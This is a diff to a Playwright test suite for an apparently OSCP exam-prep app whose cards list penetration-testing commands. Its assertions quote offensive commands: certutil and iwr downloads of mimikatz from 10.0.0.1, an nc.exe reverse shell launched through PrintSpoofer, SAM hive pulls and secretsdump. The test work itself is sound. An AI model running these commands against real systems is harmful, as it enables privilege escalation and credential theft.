@@ -48,11 +48,12 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     setup('', '[]')
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');rememberCollapse('v3-sa-postwin',false);renderAll()"); page.wait_for_timeout(600)
     P = '.task-card[data-id="v3-sa-postwin"]'
-    chips = js("return [...document.querySelectorAll('" + P + " .access-bar:not(.shell-bar) .access-chip')].map(c=>c.textContent)")
+    chips = js("return [...document.querySelectorAll('" + P + " .access-bar:not(.shell-bar):not(.pivot-bar):not(.method-bar) .access-chip')].map(c=>c.textContent)")
     chk('the post-ex card asks how you are admin here', chips == ['show all', 'Creds only (from Kali)', 'RDP session on the box', 'A shell on the box'], str(chips))
     chk('and which shell you have', js("return !!document.querySelector('" + P + " .shell-bar')"))
-    def view(route, shell):
-        js("setAccessChoice('v3-sa-postwin',arguments[0][0]);setShellChoice(arguments[0][1]);renderAll()", [route, shell]); page.wait_for_timeout(600)
+    # 2026-12-24: the dump is a method pill (AV-safe by default); this block reads the Mimikatz chain
+    def view(route, shell, method='mimikatz'):
+        js("setAccessChoice('v3-sa-postwin',arguments[0][0]);setShellChoice(arguments[0][1]);setMethodChoice(arguments[0][2]);renderAll()", [route, shell, method]); page.wait_for_timeout(600)
         return js("""const c=document.querySelector(arguments[0]);
             return {secs:[...c.querySelectorAll('.wf-section')].map(e=>e.textContent),
                     steps:[...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[(b.querySelector('.step-no')||{}).textContent,b.querySelector('code.cmd-code').textContent]),
@@ -67,12 +68,13 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     v = view('A shell on the box', 'ps')
     chk('shell route: no SHELL step, proof first, one cmd /c line for either shell', v['secs'][:2] == ['PROOF', 'DUMP'] and v['steps'][0][1].startswith('cmd /c "type C:') and 'proof.txt &' in v['steps'][0][1]
         and sum('proof.txt &' in c for c in v['all']) == 1, str(v['secs']) + str(v['steps'][:1]))
-    # 2026-12-12: every on-box line is cmd /c and stages in %TEMP%, so PowerShell and cmd share one chain
-    chk('shell route + PowerShell: the same cmd /c chain - certutil, curl and iwr into %TEMP%, no PowerShell-only twin',
+    # on-box lines are cmd /c and stage in %TEMP%; since 2026-12-23 iwr is the native form at a PowerShell prompt
+    chk('shell route + PowerShell: certutil in cmd /c, iwr in its native PowerShell form, both into Temp',
         'cmd /c "certutil -urlcache -f http://10.0.0.1:8081/mimikatz.exe %TEMP%\\mk.exe"' in v['all']
-        and 'cmd /c "powershell -c iwr http://10.0.0.1:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe"' in v['all']
-        and not any(c.startswith('iwr ') for c in v['all']), str([c[:30] for c in v['all']]))
-    chk('PowerShell pulls the hives with evil-winrm download', any(c.startswith('download ') for c in v['all']))
+        and 'iwr http://10.0.0.1:8081/mimikatz.exe -OutFile "$env:TEMP\\mk.exe"' in v['all']
+        and not any(c.startswith('cmd /c "powershell -c iwr') for c in v['all']), str([c[:70] for c in v['all']]))
+    chk('PowerShell pulls the hives with evil-winrm download',
+        'download C:/Users/<USER>/AppData/Local/Temp/sam' in view('A shell on the box', 'ps', 'avsafe')['all'])
     v = view('A shell on the box', 'cmd')
     chk('shell route + cmd: certutil, and the hives go back over an authenticated SMB share',
         any(c.startswith('cmd /c "certutil') for c in v['all']) and any(c.startswith('impacket-smbserver') and '-username' in c for c in v['all']) and not any(c.startswith('download ') for c in v['all']))
@@ -86,6 +88,16 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and v_ps['all'][v_ps['all'].index('download C:/Users/<USER>/AppData/Local/Temp/mk.txt') - 1] == 'cmd /c "echo %TEMP%"', str(v_ps['all']))
     v_rdp = view('RDP session on the box', 'cmd')
     chk('RDP route copies mk.txt to the shared drive', any('mk.txt' in c and 'tsclient' in c for c in v_rdp['all']), str([c for c in v_rdp['all'] if 'mk.txt' in c]))
+    # the upload step comes after the lines that make the file, and never shows without them
+    steps_txt = lambda: js("return [...document.querySelectorAll('" + P + " .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.textContent)")
+    for route in ('A shell on the box', 'RDP session on the box'):
+        view(route, 'cmd'); t = steps_txt()
+        up = [n for n, x in enumerate(t) if 'Upload mk.txt to Loot' in x]
+        run = [n for n, x in enumerate(t) if 'mk.exe privilege::debug' in x]
+        chk(f'{route}: Upload mk.txt to Loot sits after the mimikatz run', len(up) == 1 and run and up[0] > run[-1], f'{up} {run}')
+        view(route, 'cmd', 'avsafe')
+        chk(f'{route}: AV-safe has no mk.txt step', not any('Upload mk.txt to Loot' in x for x in steps_txt()))
+    view('RDP session on the box', 'cmd')
     chk('every mimikatz route ends with an Upload mk.txt to Loot step',
         js("return [...document.querySelectorAll('" + P + " .cmd-step')].some(e=>/Upload mk.txt to Loot/.test(e.textContent))"))
     chk('remote secretsdump writes -outputfile dump for the importer',
@@ -99,7 +111,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         js("phase=arguments[0][0];setAccessChoice('v3-sa-postlinux',arguments[0][1]);rememberCollapse('v3-sa-postlinux',false);renderAll()",
            ['Standalone: Linux Post-Exploitation', route]); page.wait_for_timeout(600)
         return js("""const c=document.querySelector(arguments[0]);
-            return {chips:[...c.querySelectorAll('.access-bar .access-chip')].map(e=>e.textContent),
+            return {chips:[...c.querySelectorAll('.access-bar:not(.pivot-bar) .access-chip')].map(e=>e.textContent),
                     shellbar:!!c.querySelector('.shell-bar'),
                     secs:[...c.querySelectorAll('.wf-section')].map(e=>e.textContent),
                     steps:[...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[(b.querySelector('.step-no')||{}).textContent,b.querySelector('code.cmd-code').textContent]),
@@ -317,7 +329,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('no other route leaks into the evil-winrm view',
         not any(c.startswith(('certutil', 'cmd /c "certutil', 'smbclient', 'scp ', 'impacket-wmiexec', 'taskkill')) for c in cmds), str([c[:20] for c in cmds]))
     heads = js("return [...document.querySelectorAll('" + C + " .wf-section')].map(h=>h.textContent)")
-    chk('each section heading appears once, in order', heads == ['KALI SETUP', 'UPLOAD', 'RUN', 'TUNNEL', 'VERIFY'], str(heads))
+    chk('each section heading appears once, in order', heads == ['KALI SETUP', 'UPLOAD', 'RUN', 'TUNNEL', 'VERIFY', 'CALLBACK THROUGH THE PIVOT'], str(heads))
     folds = js("return [...document.querySelectorAll('" + C + " .fallback-wrap')].map(d=>[d.open,d.querySelector('.fallback-sum').textContent,d.querySelectorAll('.cmd-block').length])")
     chk('three fallback folds: the proxy -api-laddr one, the upload one and the tunnel one, all collapsed',
         len(folds) == 3 and not any(f[0] for f in folds) and [f[2] for f in folds] == [1, 2, 3], str(folds))
@@ -461,7 +473,12 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         chk('its Kali lines sit together after the on-box lines, none interleaved', first > 0 and all(flags[first:]) and not any(flags[:first]), str(flags))
     chk('each Kali line carries the RUN ON KALI badge', all(b == 'RUN ON KALI' for _, k, b in lp if k), str([b for _, k, b in lp if k][:2]))
     chk('no && chaining on the low-priv card', not any('&&' in c for c, _, _ in lp))
-    chk('a Kali-only card shows no badges', js("phase='AD Set: 6 Spray & Paths';renderAll();return document.querySelectorAll('.task-card[data-id=\"v3-ad-3\"] .kali-badge').length") == 0)
+    # every card on these tabs whose visible lines are all Kali; the roast card is mixed now (it has a Windows line)
+    kali_only = js("""const out=[];for(const ph of ['AD Set: 1 Breach','AD Set: 5 Find next host','AD Set: 6 Spray & Paths']){phase=ph;renderAll();
+        for(const c of document.querySelectorAll('#checks .task-card')){const i=data.find(x=>x.id===c.dataset.id);if(!i)continue;
+          const L=(i.commands||[]).concat(i.alternatives||[]).filter(x=>!x.step);
+          if(L.length&&L.every(x=>x.env==='kali')&&c.querySelector('.cmd-block'))out.push([i.id,c.querySelectorAll('.kali-badge').length])}}return out""")
+    chk('a Kali-only card shows no badges', bool(kali_only) and all(n == 0 for _, n in kali_only), str(kali_only))
     # route pickers default to the box's Access
     js("""phase='AD Set: 4 Pivot';renderAll();document.querySelector('.task-card[data-id="v3-pivot-0"]').classList.remove('collapsed')""")
     page.wait_for_timeout(600)
@@ -493,12 +510,13 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             secs:[...c.querySelectorAll('.wf-section')].map(e=>e.textContent)}""", PT)
     v = pview()
     chk('Potato card defaults to evil-winrm from the box', v['on'] == ['evil-winrm'], str(v['on']))
-    chk('evil-winrm: check spooler, Kali, certutil downloads, PrintSpoofer -c callback',
+    chk('evil-winrm: check spooler, Kali, iwr downloads, PrintSpoofer -c callback',
         v['secs'] == ['CHECK', 'KALI', 'DOWNLOAD', 'RUN', 'NO SHELL BACK'] and 'sc.exe query spooler' in v['steps']
-        and 'sudo rlwrap nc -lvnp 443' in v['steps'] and any(c.startswith('cmd /c "certutil') and 'PrintSpoofer' in c and '%TEMP%\\ps.exe' in c for c in v['steps'])
+        and 'sudo rlwrap nc -lvnp 443' in v['steps'] and any(c.startswith('cmd /c "powershell -c iwr ') and 'PrintSpoofer' in c and '%TEMP%\\ps.exe' in c for c in v['steps'])
         and v['steps'].index('cmd /c "%TEMP%\\ps.exe -c %TEMP%\\r.bat"') == v['steps'].index('cmd /c "echo %TEMP%\\nc.exe 10.0.0.1 443 -e cmd.exe > %TEMP%\\r.bat"') + 1, str(v['secs']) + str(v['steps']))
-    chk('evil-winrm: iwr is the fallback, no -i step, no tsclient copies, no inner quotes on any on-box line',
-        any(c.startswith('cmd /c "powershell -c iwr ') for c in v['all']) and not any('iwr ' in c for c in v['steps'])
+    # iwr is lifted over certutil on evil-winrm and reverse shells (preferOn), certutil folds under it
+    chk('evil-winrm: certutil is the fallback, no -i step, no tsclient copies, no inner quotes on any on-box line',
+        any(c.startswith('cmd /c "certutil ') for c in v['all']) and not any('certutil' in c for c in v['steps'])
         and not any(' -i -c ' in c or 'tsclient' in c for c in v['all'])
         and not any(c.startswith('cmd /c "') and '"' in c[8:-1] for c in v['all']), str([c[:30] for c in v['all']]))
     chk('no && chaining anywhere on the card, the whoami proof writes into %TEMP% and is read back with type',
@@ -624,8 +642,9 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('v3-sa-37b (PowerUp + Seatbelt) carries the reading leads for both tools',
         ['v3-sa-38', 'v3-wpe-10', 'v3-sa-42'] in w37b and ['v3-sa-41'] in w37b and ['v3-sa-39'] in w37b, str(w37b))
     js("setAccessChoice('v3-sa-37','RDP');renderAll()"); page.wait_for_timeout(300)
-    lst = js("return data.flatMap(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);return L.map((c,n)=>c.cmd==='sudo rlwrap nc -lvnp 443'?[i.id,(L[n+1]||{}).cmd]:null).filter(Boolean)})")
-    chk('every sudo rlwrap listener is followed by the plain sudo nc fallback', lst and all(n == 'sudo nc -lvnp 443' for _, n in lst), str(lst[:3]))
+    # a primary command cannot have its fallback on the next line (payloads follow it), so look further down the card
+    lst = js("return data.flatMap(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);return L.map((c,n)=>c.cmd==='sudo rlwrap nc -lvnp 443'?[i.id,L.slice(n+1).some(x=>x.cmd==='sudo nc -lvnp 443')]:null).filter(Boolean)})")
+    chk('every sudo rlwrap listener has the plain sudo nc fallback after it', lst and all(ok for _, ok in lst), str([x for x in lst if not x[1]]))
     chk('the sectioned card still shows its install warning', 'Not in stock Kali' in js("return document.querySelector('.task-card[data-id=\"v3-sa-37\"] .cmd-list').textContent"))
     p = rv('v3-sa-39')
     chk('Potato card on RDP: Remmina primary, copies, a ps/gp file check before ps.exe -i',
@@ -647,13 +666,13 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
 
     # ── post-ex in cmd after a potato: certutil, then curl -o, then powershell -c iwr ──
     js("""localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');localStorage.removeItem('oscp-atlas-shell');state.active=0;setLastRoute('A shell on the box');save();fields();
-          setPhase('AD Set: 3 High priv acc');setAccessChoice('v3-sa-postwin','A shell on the box');rememberCollapse('v3-sa-postwin',false);renderAll()""")
+          setPhase('AD Set: 3 High priv acc');setAccessChoice('v3-sa-postwin','A shell on the box');setMethodChoice('mimikatz');rememberCollapse('v3-sa-postwin',false);renderAll()""")
     page.wait_for_timeout(700)
     pc = js("""const c=document.querySelector('.task-card[data-id="v3-sa-postwin"]');
         return {shell:(c.querySelector('.shell-bar .access-chip.on')||{}).textContent,
-          fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)}""")
+          fold:[...c.querySelectorAll('.cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)}""")
     chk('reverse-shell box: post-ex defaults to the cmd shell', (pc['shell'] or '').startswith('cmd'), str(pc['shell']))
-    chk('cmd download fallbacks: curl -o (never -OutFile) and powershell -c iwr, no bare iwr',
+    chk('cmd downloads: curl -o (never -OutFile) and powershell -c iwr, no bare iwr',
         any(c.startswith('cmd /c "curl ') and ' -o %TEMP%' in c and '-OutFile' not in c for c in pc['fold'])
         and any(c.startswith('cmd /c "powershell -c iwr') for c in pc['fold']) and not any(c.startswith('iwr ') for c in pc['fold']), str(pc['fold'][:6]))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');localStorage.removeItem('oscp-atlas-shell');setLastRoute('');save();fields()")
@@ -734,7 +753,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         for(const a of (i.commands||[]).concat(i.alternatives||[])){const t=a.cmd.trim();if(!t)continue;
           (seen[i.phase+'|'+t]=seen[i.phase+'|'+t]||new Set()).add(i.id)}}
         return Object.entries(seen).filter(([k,s])=>s.size>1).map(([k,s])=>k.split('|')[1]+' <- '+[...s].join(','))""")
-    allow = ["xfreerdp3 /v:", 'net localgroup administrators', 'sc.exe qc <ServiceName>', 'cmd /c "sc.exe stop <ServiceName> && sc.exe start <ServiceName>"', 'cmdkey /list']
+    allow = ["xfreerdp3 /v:", 'listener_add --addr ', 'net localgroup administrators', 'sc.exe qc <ServiceName>', 'cmd /c "sc.exe stop <ServiceName> && sc.exe start <ServiceName>"', 'cmdkey /list']
     chk('Windows tabs: repeated commands are only the allowlisted / role-twin ones',
         all(any(d.startswith(a) for a in allow) for d in dup), str(dup))
     # 2026-12-12: v4-wpe-read deleted; its leads live on v3-sa-37 + v3-sa-37b.
@@ -746,8 +765,9 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and 'v3-wpe-11' in links['sch'] and 'v8-sa-proof-win' in links['post'], str(links))
 
     # ── 2026-12-11: evil-winrm download/upload use forward slashes ──
+    # the MSSQL card's upload runs inside impacket-mssqlclient, not evil-winrm
     chk('no evil-winrm download/upload line has a backslash path',
-        not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>/^(download|upload) /.test(a.cmd)&&a.cmd.includes('\\\\')))"))
+        not js("return data.some(i=>i.id!=='v6-exp-mssql'&&(i.commands||[]).concat(i.alternatives||[]).some(a=>/^(download|upload) /.test(a.cmd)&&a.cmd.includes('\\\\')))"))
     chk('the WinPEAS download line uses forward slashes and notes the launch folder',
         js("""const a=data.find(i=>i.id==='v3-sa-37').alternatives.find(x=>/^download /.test(x.cmd));
             return a.cmd==='download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt'&&/folder you launched evil-winrm from/.test(a.explanation)"""))
